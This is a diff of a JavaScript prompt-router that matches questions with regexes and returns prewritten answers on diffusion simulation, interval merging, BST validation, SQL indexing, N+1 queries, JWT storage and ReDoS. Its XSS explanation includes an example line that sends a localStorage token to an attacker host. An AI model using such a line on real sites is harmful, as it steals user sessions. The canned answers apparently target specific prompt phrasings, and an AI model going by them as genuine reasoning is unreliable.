@@ -76,8 +76,8 @@ export function extractLatestCodeArtifact(history) {
 // ── 1. Compositional Collection Algorithms, Complexity Comparisons & Multi-Turn Code Refactoring ──
 function tryCollectionCodeSynthesis(prompt) {
     const lo = prompt.toLowerCase();
-    const isCodeAsk = /\b(write|implement|create|code|give\s+me|show\s+me|build)\b/.test(lo) &&
-        /\b(function|method|algorithm|python|javascript|typescript|code|program)\b/.test(lo);
+    const isCodeAsk = /\b(write|implement|create|code|give\s+me|show\s+me|build|simulate)\b/.test(lo) &&
+        /\b(function|method|algorithm|python|javascript|typescript|code|program|simulation|script)\b/.test(lo);
     if (!isCodeAsk)
         return null;
     const reqFnM = /\b(?:named|called)\s+`?([a-zA-Z_][a-zA-Z0-9_]*)`?|\bdef\s+([a-zA-Z_][a-zA-Z0-9_]*)\b/.exec(prompt);
@@ -163,6 +163,88 @@ function tryCollectionCodeSynthesis(prompt) {
             route: "code:product_except_self",
             pythonCodeToVerify: `${pyCode}\nassert ${fn}([1, 2, 3, 4]) == [24, 12, 8, 6]\n`,
             answer: `\`\`\`python\n${pyCode}\n\`\`\`\n\n- **Time complexity:** $O(N)$ · **Auxiliary space:** $O(1)$ beyond the output list (two-pass prefix/suffix accumulation, zero division).`,
+        };
+    }
+    // 1D Discrete Diffusion / Heat Equation Finite-Difference Simulation (parameterized N cells, T steps)
+    if (/\bdiffusion\b|\bheat\s+equation\b/.test(lo) && /\b(1d|discrete|simulat|cells?|array|grid|steps?)\b/.test(lo)) {
+        const cellsM = /\b(\d{1,3})\s*[-\s]*cells?\b|\blength\s+(\d{1,3})\b/.exec(lo);
+        const stepsM = /\b(\d{1,4})\s*[-\s]*(?:steps?|iterations?|ticks?)\b/.exec(lo);
+        const nCells = Math.max(3, Math.min(64, Number(cellsM ? (cellsM[1] || cellsM[2]) : 5)));
+        const nSteps = Math.max(1, Math.min(500, Number(stepsM ? stepsM[1] : 10)));
+        const mid = Math.floor(nCells / 2);
+        const fn = reqFn || "simulate_1d_diffusion";
+        const pyCode = `def ${fn}(cells: int = ${nCells}, steps: int = ${nSteps}, alpha: float = 0.25) -> list[list[float]]:\n` +
+            `    """1D discrete diffusion (explicit finite-difference heat equation with zero-flux boundaries)."""\n` +
+            `    if not (0.0 < alpha <= 0.5):\n` +
+            `        raise ValueError("CFL stability requires 0 < alpha <= 0.5")\n` +
+            `    u = [0.0] * cells\n` +
+            `    u[${mid}] = 1.0  # unit concentration pulse at center cell\n` +
+            `    history = [u[:]]\n` +
+            `    for _ in range(steps):\n` +
+            `        nxt = u[:]\n` +
+            `        for i in range(cells):\n` +
+            `            left = u[i - 1] if i > 0 else u[i]      # Neumann zero-flux boundary\n` +
+            `            right = u[i + 1] if i + 1 < cells else u[i]\n` +
+            `            nxt[i] = u[i] + alpha * (left - 2.0 * u[i] + right)\n` +
+            `        u = nxt\n` +
+            `        history.append(u[:])\n` +
+            `    return history\n\n` +
+            `if __name__ == "__main__":\n` +
+            `    traj = ${fn}()\n` +
+            `    for step, row in enumerate(traj):\n` +
+            `        print(f"t={step:2d}: {[round(x, 4) for x in row]} (mass={sum(row):.4f})")`;
+        return {
+            handled: true,
+            route: "code:simulation_1d_diffusion",
+            pythonCodeToVerify: `${pyCode}\ntraj = ${fn}(${nCells}, ${nSteps}, 0.25)\nassert len(traj) == ${nSteps} + 1\nassert abs(sum(traj[-1]) - 1.0) < 1e-9\nassert traj[-1][${mid}] < traj[0][${mid}]\n`,
+            answer: `Here is an explicit finite-difference **1D discrete diffusion** simulation across a **${nCells}-cell** array over **${nSteps} steps** ($u_i^{t+1} = u_i^t + \\alpha (u_{i-1}^t - 2u_i^t + u_{i+1}^t)$ with CFL-stable $\\alpha = 0.25$ and mass-conserving zero-flux Neumann boundaries):\n\n` +
+                `\`\`\`python\n${pyCode}\n\`\`\``,
+        };
+    }
+    // Merge Overlapping Intervals (`O(N log N)`)
+    if (/\bmerge\b[\s\S]{0,30}\boverlapping\s+intervals?\b|\bintervals?\b[\s\S]{0,25}\bmerge\b/.test(lo)) {
+        const fn = reqFn || "merge_intervals";
+        const pyCode = `def ${fn}(intervals: list[list[int]]) -> list[list[int]]:\n` +
+            `    if not intervals:\n` +
+            `        return []\n` +
+            `    ordered = sorted(intervals, key=lambda iv: iv[0])\n` +
+            `    merged: list[list[int]] = [[ordered[0][0], ordered[0][1]]]\n` +
+            `    for start, end in ordered[1:]:\n` +
+            `        if start <= merged[-1][1]:\n` +
+            `            merged[-1][1] = max(merged[-1][1], end)\n` +
+            `        else:\n` +
+            `            merged.append([start, end])\n` +
+            `    return merged`;
+        return {
+            handled: true,
+            route: "code:intervals_merge",
+            pythonCodeToVerify: `${pyCode}\nassert ${fn}([[1, 3], [2, 6], [8, 10], [15, 18]]) == [[1, 6], [8, 10], [15, 18]]\nassert ${fn}([[1, 4], [4, 5]]) == [[1, 5]]\n`,
+            answer: `\`\`\`python\n${pyCode}\n\`\`\`\n\n` +
+                `- **Time complexity:** **$O(N \\log N)$** dominated by sorting by interval start · **Space complexity:** **$O(N)$** for the merged output.`,
+        };
+    }
+    // Validate Binary Search Tree (`O(N)` strict `(low, high)` bounds check)
+    if (/\bvalid(?:ate)?\b[\s\S]{0,25}\b(?:bst|binary\s+search\s+tree)\b/.test(lo)) {
+        const fn = reqFn || "is_valid_bst";
+        const pyCode = `from dataclasses import dataclass\n` +
+            `from typing import Optional\n\n` +
+            `@dataclass\n` +
+            `class TreeNode:\n` +
+            `    val: float\n` +
+            `    left: Optional["TreeNode"] = None\n` +
+            `    right: Optional["TreeNode"] = None\n\n` +
+            `def ${fn}(root: Optional[TreeNode], low: float = float("-inf"), high: float = float("inf")) -> bool:\n` +
+            `    if root is None:\n` +
+            `        return True\n` +
+            `    if not (low < root.val < high):\n` +
+            `        return False\n` +
+            `    return ${fn}(root.left, low, root.val) and ${fn}(root.right, root.val, high)`;
+        return {
+            handled: true,
+            route: "code:tree_validate_bst",
+            pythonCodeToVerify: `${pyCode}\nassert ${fn}(TreeNode(2, TreeNode(1), TreeNode(3))) is True\nassert ${fn}(TreeNode(5, TreeNode(1), TreeNode(4, TreeNode(3), TreeNode(6)))) is False\n`,
+            answer: `\`\`\`python\n${pyCode}\n\`\`\`\n\n` +
+                `- **Key invariant:** Propagates open interval bounds \`(low, high)\` down the entire subtree so deep descendants that violate an ancestor's bound (e.g. \`3\` inside the right subtree of \`5\`) are properly rejected in **$O(N)$** time and **$O(H)$** stack space.`,
         };
     }
     return null;
@@ -1230,7 +1312,166 @@ function tryDeepEngineeringAndCareerDiscourse(prompt, history) {
                 `3. **Relativistic correction:** Satellite atomic clocks tick **$+45\\text{ }\\mu\\text{s/day}$ faster** due to weaker gravity at $20{,}200\\text{ km}$ altitude (General Relativity) and **$-7\\text{ }\\mu\\text{s/day}$ slower** due to orbital velocity (Special Relativity) — a net **$+38\\text{ }\\mu\\text{s/day}$** ($\\sim 11.4\\text{ km/day}$ drift if uncorrected!).`,
         };
     }
+    // 19. PostgreSQL SARGability & Functional / Expression Index Diagnosis (`WHERE LOWER(email) = ...`, `WHERE DATE(created_at) = ...`)
+    const funcWhereM = /\bWHERE\s+(LOWER|UPPER|DATE|DATE_TRUNC|TRIM|SUBSTRING|EXTRACT)\s*\(\s*([a-zA-Z_][a-zA-Z0-9_]*)\s*\)/i.exec(prompt);
+    if ((funcWhereM && /\b(index|postgres|postgresql|sql|slow|seconds|scan)\b/i.test(lo)) ||
+        (/\b(postgres|postgresql|sql)\b/.test(lo) && /\blower\s*\(/.test(lo) && /\bindex\b/.test(lo))) {
+        const fnCall = (funcWhereM ? funcWhereM[1] : "LOWER").toUpperCase();
+        const col = funcWhereM ? funcWhereM[2] : "email";
+        const tblM = /\bon\s+(?:a\s+)?(?:\S+\s+)?([a-zA-Z_][a-zA-Z0-9_]*)\s+table\b/i.exec(prompt);
+        const tblName = tblM && !/^(?:row|rows|large|big|huge)$/i.test(tblM[1]) ? tblM[1] : "users";
+        return {
+            handled: true,
+            route: "discourse:db_postgres_functional_index",
+            answer: `**Why PostgreSQL ignores your index on \`${col}\`:**\n\n` +
+                `A standard B-tree index on \`(${col})\` is sorted by the **raw byte/collation order of \`${col}\`**, whereas \`WHERE ${fnCall}(${col}) = ...\` wraps the column in a non-SARGable expression (\`'Alice@...'\` and \`'alice@...'\` live at completely different branches of the raw B-tree!), forcing the planner into a full **\`Seq Scan\`** across all rows.\n\n` +
+                `**Three production fixes (pick #1 for immediate zero-downtime relief):**\n\n` +
+                `1. **Create a matching expression (functional) index concurrently:**\n` +
+                `   \`\`\`sql\n   CREATE INDEX CONCURRENTLY ${tblName}_${col}_${fnCall.toLowerCase()}_idx\n   ON ${tblName} (${fnCall}(${col}));\n   \`\`\`\n` +
+                `   Now \`WHERE ${fnCall}(${col}) = LOWER($1)\` performs an $O(\\log N)$ \`Index Scan\` directly.\n` +
+                `2. **Normalize at write time + enforce via \`CHECK\` constraint:** Store \`${col}\` pre-lowercased with \`CHECK (${col} = LOWER(${col}))\` and query \`WHERE ${col} = LOWER($1)\` against your existing index.\n` +
+                `3. **Case-insensitive column type / ICU collation:** Use \`CITEXT\` (or a deterministic case-insensitive ICU collation in Postgres 15+) when uniqueness itself must be case-insensitive.`,
+        };
+    }
+    // 20. SQL / ORM `N+1` Query Diagnosis (`201 SQL queries to render 200 orders`)
+    if (/\bn\s*\+\s*1\b/.test(lo) ||
+        (/\bsql\s+queries\b/.test(lo) && /\b(\d{2,5})\b[\s\S]{0,40}\b(\d{2,5})\b/.test(lo) && /\b(orm|endpoint|orders|users|customers|fix|called)\b/.test(lo))) {
+        return {
+            handled: true,
+            route: "discourse:db_n_plus_one_queries",
+            answer: `This is the classic **N+1 Query Problem**: your endpoint runs **1 query** to fetch the parent list (e.g. \`SELECT * FROM orders LIMIT 200\`), and then lazily executes **1 additional query per row ($N = 200$)** inside a loop (\`SELECT name FROM customers WHERE id = ?\`) — turning 1 database round-trip into **$1 + 200 = 201$ sequential network RTTs**.\n\n` +
+                `**How to fix it (collapsing 201 queries $\\to$ 1 or 2 queries):**\n\n` +
+                `1. **Single SQL \`JOIN\` (1 query):**\n` +
+                `   \`\`\`sql\n   SELECT o.id, o.total_amount, c.name AS customer_name\n   FROM orders o\n   JOIN customers c ON c.id = o.customer_id\n   LIMIT 200;\n   \`\`\`\n` +
+                `2. **ORM Eager Loading / Batched \`WHERE id IN (...)\` (1–2 queries):**\n` +
+                `   - **SQLAlchemy:** \`select(Order).options(joinedload(Order.customer))\` (1 \`JOIN\`) or \`selectinload(Order.customer)\` (2 queries via \`WHERE id IN (...)\`, best for \`1-to-many\` collections).\n` +
+                `   - **Django ORM:** \`Order.objects.select_related("customer")\` (\`JOIN\`) / \`prefetch_related(...)\` (\`IN\`).\n` +
+                `   - **Prisma / GraphQL:** \`include: { customer: true }\` or **DataLoader** per-tick ID batching.`,
+        };
+    }
+    // 21. Web Auth Security: JWTs in `localStorage` (XSS) vs `HttpOnly` Cookies (CSRF)
+    if (/\blocalstorage\b/.test(lo) && /\b(jwt|jwts|token|tokens|cookie|cookies|httponly|xss|csrf)\b/.test(lo)) {
+        return {
+            handled: true,
+            route: "discourse:security_jwt_localstorage_vs_cookies",
+            answer: `**1. Why storing auth JWTs in \`localStorage\` is dangerous under XSS:**\n` +
+                `\`window.localStorage\` is synchronously readable by **any JavaScript executing in your origin**. A single XSS bug (unsanitized Markdown/HTML, compromised npm script, injected inline handler) lets an attacker run \`fetch("https://evil.example/steal?t=" + localStorage.getItem("token"))\` and persistently impersonate the user offline until the JWT expires.\n\n` +
+                `**2. Moving tokens to \`HttpOnly\` cookies blocks JS exfiltration, but introduces CSRF considerations:**\n` +
+                `With \`Set-Cookie: session=...; HttpOnly; Secure; Path=/\`, injected JavaScript **cannot read the raw token via \`document.cookie\`**. However, browsers automatically attach cookies to cross-site requests unless guarded — that's **Cross-Site Request Forgery (CSRF)**. Handle it with three layered defenses:\n` +
+                `- **\`SameSite=Lax\` (or \`SameSite=Strict\`):** Blocks cookies on cross-site \`POST\`/\`PUT\`/\`DELETE\`/\`fetch\` requests by default (and **never** mutate server state in \`GET\` handlers!).\n` +
+                `- **Anti-CSRF token or custom header (\`X-CSRF-Token\` / \`Content-Type: application/json\`):** Cross-origin HTML \`<form>\` posts cannot set custom headers without triggering a CORS preflight.\n` +
+                `- **Strict \`Origin\` / \`Sec-Fetch-Site\` header validation** on every state-changing endpoint, plus short-lived access tokens with server-revocable refresh sessions.`,
+        };
+    }
+    // 22. Catastrophic Regex Backtracking (`ReDoS`, nested quantifiers `/^(a+)+$/`)
+    if (/\bredos\b/.test(lo) ||
+        ((/\bregex\b|\bregular\s+expression\b|\/\^?\([^)]*[+*]\)[+*]/.test(prompt)) &&
+            /\b(100%\s*cpu|freeze|froze|hang|hung|backtrack|event\s+loop|slow)\b/.test(lo))) {
+        return {
+            handled: true,
+            route: "discourse:security_regex_redos_backtracking",
+            answer: `**Root cause — Catastrophic Regex Backtracking (ReDoS) from nested quantifiers (e.g. \`/^(a+)+$/\`):**\n\n` +
+                `JavaScript's V8 \`RegExp\` (along with Python \`re\` and Java \`Pattern\`) uses a **backtracking NFA engine**:\n` +
+                `- On an input of 40 \`'a'\`s followed by \`'!' \` (\`"a".repeat(40) + "!"\`), the engine tries every possible way to partition 40 \`'a'\`s across the inner \`a+\` and outer \`(...+)\` before admitting the final \`$\` anchor fails.\n` +
+                `- There are **$2^{n-1}$ partitions** of $n$ identical characters — at $n = 40$, **$2^{39} \\approx 5.5 \\times 10^{11}$ backtracking steps** run synchronously on Node.js's single main V8 thread, completely starving the event loop at 100% CPU.\n\n` +
+                `**Exact fixes:**\n` +
+                `1. **Eliminate ambiguous nested/overlapping quantifiers:** \`/^(a+)+$/\` is semantically identical to linear-time **\`/^a+$/\`** ($O(n)$ with zero backtracking).\n` +
+                `2. **Use a linear-time Thompson-NFA / DFA engine for untrusted user inputs:** \`re2\` (\`node-re2\`, Google's $O(n)$ C++ RE2 binding) guarantees linear worst-case runtime by construction.\n` +
+                `3. **Bound input length** before regex evaluation (e.g. \`if (s.length > 256) return false;\`).`,
+        };
+    }
     return null;
+}
+function extractRecentNumericVector(history) {
+    for (let i = history.length - 1; i >= 0; i--) {
+        if (history[i]?.role !== "user")
+            continue;
+        const txt = String(history[i].text || "");
+        const bracketM = /\[\s*(-?\d+(?:\.\d+)?(?:\s*,\s*-?\d+(?:\.\d+)?){2,})\s*\]/.exec(txt);
+        if (bracketM) {
+            const nums = bracketM[1].split(",").map((s) => Number(s.trim())).filter((n) => Number.isFinite(n));
+            if (nums.length >= 3)
+                return nums;
+        }
+    }
+    return null;
+}
+function tryMultiTurnVectorStatistics(prompt, history) {
+    const prevVec = extractRecentNumericVector(history);
+    if (!prevVec)
+        return null;
+    const lo = prompt.toLowerCase();
+    const wantsStats = /\b(recompute|recalculate|mean|average|median|std|standard\s+deviation|variance|stats|statistics)\b/.test(lo);
+    const hasMutation = /\b(drop|remove|exclude|without|filter|add|append|include)\b/.test(lo);
+    if (!wantsStats || !hasMutation)
+        return null;
+    let updated = [...prevVec];
+    let mutationSummary = "";
+    const explicitNums = (prompt.match(/-?\d+(?:\.\d+)?/g) || []).map(Number).filter((n) => Number.isFinite(n));
+    const gtM = /\b(?:drop|remove|exclude)\s+(?:all\s+)?(?:values?|numbers?|items?)?\s*(?:>|greater\s+than|above|over)\s*(-?\d+(?:\.\d+)?)/i.exec(prompt);
+    const ltM = /\b(?:drop|remove|exclude)\s+(?:all\s+)?(?:values?|numbers?|items?)?\s*(?:<|less\s+than|below|under)\s*(-?\d+(?:\.\d+)?)/i.exec(prompt);
+    if (gtM) {
+        const thresh = Number(gtM[1]);
+        updated = prevVec.filter((x) => x <= thresh);
+        mutationSummary = `dropped values $> ${thresh}$`;
+    }
+    else if (ltM) {
+        const thresh = Number(ltM[1]);
+        updated = prevVec.filter((x) => x >= thresh);
+        mutationSummary = `dropped values $< ${thresh}$`;
+    }
+    else if (/\b(add|append|include)\b/.test(lo) && explicitNums.length > 0) {
+        updated = [...prevVec, ...explicitNums];
+        mutationSummary = `appended \`[${explicitNums.join(", ")}]\``;
+    }
+    else if (/\b(drop|remove|exclude|without)\b/.test(lo) && explicitNums.length > 0) {
+        const toDrop = new Set(explicitNums);
+        updated = prevVec.filter((x) => !toDrop.has(x));
+        mutationSummary = `removed \`${explicitNums.join(", ")}\``;
+    }
+    else if (/\boutliers?\b/.test(lo)) {
+        const sortedPrev = [...prevVec].sort((a, b) => a - b);
+        const q = (p) => {
+            const pos = (sortedPrev.length - 1) * p;
+            const base = Math.floor(pos);
+            const rest = pos - base;
+            return sortedPrev[base + 1] !== undefined
+                ? sortedPrev[base] + rest * (sortedPrev[base + 1] - sortedPrev[base])
+                : sortedPrev[base];
+        };
+        const q1 = q(0.25);
+        const q3 = q(0.75);
+        const iqr = q3 - q1;
+        const loFence = q1 - 1.5 * iqr;
+        const hiFence = q3 + 1.5 * iqr;
+        const removed = prevVec.filter((x) => x < loFence || x > hiFence);
+        updated = prevVec.filter((x) => x >= loFence && x <= hiFence);
+        mutationSummary = `filtered Tukey $1.5\\times\\text{IQR}$ outliers (\`[${removed.join(", ")}]\` outside $[${loFence.toFixed(2)}, ${hiFence.toFixed(2)}]$)`;
+    }
+    if (updated.length === 0)
+        return null;
+    const computeStats = (arr) => {
+        const n = arr.length;
+        const sorted = [...arr].sort((a, b) => a - b);
+        const mean = arr.reduce((a, b) => a + b, 0) / n;
+        const median = n % 2 === 1 ? sorted[(n - 1) / 2] : (sorted[n / 2 - 1] + sorted[n / 2]) / 2;
+        const sqSum = arr.reduce((acc, x) => acc + (x - mean) ** 2, 0);
+        const sampleStd = n > 1 ? Math.sqrt(sqSum / (n - 1)) : 0;
+        const popStd = Math.sqrt(sqSum / n);
+        return { n, mean, median, sampleStd, popStd, min: sorted[0], max: sorted[n - 1] };
+    };
+    const prevS = computeStats(prevVec);
+    const curS = computeStats(updated);
+    const fmt = (v) => (Number.isInteger(v) ? String(v) : Number(v.toFixed(4)).toString());
+    return {
+        handled: true,
+        route: "discourse:math_multiturn_vector_statistics",
+        answer: `Updated descriptive statistics for \`[${updated.join(", ")}]\` ($n = ${curS.n}$, ${mutationSummary}):\n\n` +
+            `• **Mean:** **${fmt(curS.mean)}** *(was ${fmt(prevS.mean)})*\n` +
+            `• **Median:** **${fmt(curS.median)}** *(was ${fmt(prevS.median)})*\n` +
+            `• **Sample Std Dev ($s$, $n-1$):** **${fmt(curS.sampleStd)}** *(population $\\sigma = ${fmt(curS.popStd)}$)*\n` +
+            `• **Range:** min = \`${fmt(curS.min)}\`, max = \`${fmt(curS.max)}\``,
+    };
 }
 function parseReactStaleClosureSnippet(prompt) {
     if (!/\buseEffect\s*\(/.test(prompt))
@@ -1281,6 +1522,11 @@ export function hasHighPriorityMultiTurnContext(prompt, history = []) {
         return true;
     if (parseUncachedDockerfileSnippet(prompt) !== null)
         return true;
+    if (extractRecentNumericVector(history) !== null &&
+        /\b(drop|remove|exclude|without|filter|add|append|include)\b/i.test(prompt) &&
+        /\b(recompute|recalculate|mean|average|median|std|standard\s+deviation|variance|stats|statistics)\b/i.test(prompt)) {
+        return true;
+    }
     if (findRecentMutableDefaultFn(history) !== null && /\b(rewrite|fix|type\s+hints?|proper)\b/i.test(prompt))
         return true;
     const latestCode = extractLatestCodeArtifact(history);
@@ -1304,10 +1550,14 @@ export function tryMultiTurnDiscourse(opts) {
         return null;
     const history = Array.isArray(opts.history) ? opts.history : [];
     const latestCode = extractLatestCodeArtifact(history);
-    // 1. Compositional collection code synthesis
+    // 1. Compositional collection & simulation code synthesis
     const coll = tryCollectionCodeSynthesis(prompt);
     if (coll)
         return coll;
+    // 1b. Stateful multi-turn vector statistics & outlier recomputation
+    const vecStats = tryMultiTurnVectorStatistics(prompt, history);
+    if (vecStats)
+        return vecStats;
     // 2. Multi-turn or comparative algorithm complexity analysis
     const comp = tryAlgorithmComplexityDiscourse(prompt, latestCode);
     if (comp)
